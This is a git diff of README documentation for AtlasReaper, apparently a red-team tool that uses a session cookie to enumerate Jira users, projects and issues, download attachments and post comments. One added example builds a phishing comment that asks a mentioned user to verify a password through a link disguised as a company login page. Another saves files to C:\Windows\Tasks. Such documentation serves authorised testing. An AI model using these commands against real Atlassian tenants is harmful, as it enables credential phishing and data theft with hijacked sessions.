@@ -75,15 +75,17 @@ PS C:\> .\AtlasReaper.exe jira addcomment --help
 
 **Example**
 
-This example uses all of the flags. This will @/mention (`--at`) the user associated with the provided user id. It leaves a message (`-m`) and adds a deceptive link. The deceptive link will appear to be for https://stricklandpropane.com/login, but will actually go to https://example.com/login
+This example uses all of the flags. This will @/mention (`--at`) the user associated with the provided user id. It leaves a message (`-m`) and adds a deceptive link. The deceptive link will appear to be for the link text, https://stricklandpropane.com/login, specified with the `-t/--text` flag. The href will actually go to https://example.com/login, specified in the `-l/--link` flag.
 
 ```
 PS C:\> .\AtlasReaper.exe jira addcomment `
-    -u $URL -c $COOKIE -i DEV-1 `
+	--at e97bdc83f25a6e109e8c7a4d
+    -i DEV-1 `
     -m "Can you verify your password here?" `
     -l "https://example.com/login" `
     -t "https://stricklandpropane.com/login" `
-    --at e97bdc83f25a6e109e8c7a4d
+    -u $URL `
+    -c $COOKIE 
 ```
 
 ## Attach
@@ -154,6 +156,8 @@ PS C:\> .\AtlasReaper.exe jira createissue --help
 
 ## Download
 
+The download subcommand can be used to download attachments discovered on issues. Attachments are supplied with the `-a/--attachments` flag in a comma separated list. Supply the `-o/--output` flag to set the directory to save the attachments to. Attachment ids can be retrieved using the [listattachments](#ListAttachments) subcommand.
+
 **Help**
 
 ```
@@ -175,6 +179,16 @@ PS C:\> .\AtlasReaper.exe jira download --help
 ```
 
 **Example**
+
+In this example, the download subcommand is used to download an attachment with id `10000` to the `C:\Windows\Tasks\` directory.
+
+```
+PS C:\> .\AtlasReaper.exe jira download `
+	-a 10000 `
+	-o "C:\Windows\Tasks\" `
+	-u $URL `
+	-c $COOKIE
+```
 
 ## ListAttachments
 
@@ -244,10 +258,15 @@ AtlasReaper 1.0.0.0
 
 **Example**
 
-This example lists issues from the DEV project and includes the comments and attachments for the issue. 
+This example lists issues from the `DEV` project and includes the comments and attachments for the issue. 
 
 ```
-PS C:\> .\AtlasReaper.exe jira listissues -u $URL -c $COOKIE -p DEV --attachments --comments
+PS C:\> .\AtlasReaper.exe jira listissues ` 
+	-p DEV ` 
+	--attachments ` 
+	--comments `
+	-u $URL `
+	-c $COOKIE
 
 Authenticated as: Hank Hill
   Issue Title    : Password Reset
@@ -306,7 +325,9 @@ AtlasReaper 1.0.0.0
 **Example**
 
 ```
-PS C:\> .\AtlasReaper.exe jira listprojects -u $URL -c $COOKIE
+PS C:\> .\AtlasReaper.exe jira listprojects `
+	-u $URL `
+	-c $COOKIE
 
 Authenticated as: Hank Hill
 
@@ -330,7 +351,6 @@ Total projects = 1
 ```
 
 ## ListUsers
-
 
 The `listusers` subcommand lists out all users of the Atlassian tenant. The `--full` switch outputs additional information about each user, including the User Id and status of the user. The User Id can be used in other operations to mention one or more users.
 
@@ -357,8 +377,13 @@ AtlasReaper 1.0.0.0
 
 **Example**
 
+This example lists users in the Atlassian tenant using the `--full` switch to output the additional information about users. The user id can be used in several attacks to @/mention users.
+
 ```
-PS C:\> .\AtlasReaper.exe jira listusers -u $URL -c $COOKIE --full
+PS C:\> .\AtlasReaper.exe jira listusers `
+	--full `
+	-u $URL `
+	-c $COOKIE
 
 Authenticated as: Hank Hill
 User Name : Buck Strickland
@@ -373,6 +398,8 @@ User Email: hank.hill@stricklandpropane.com
 ```
 
 ## Search
+
+The search subcommand allows searching by keyword with the `-q/--query` flag. It is possible to use the `--attachments` and `--comments` flags to include attachments and comments for issues returned with by the search query.
 
 **Help**
 
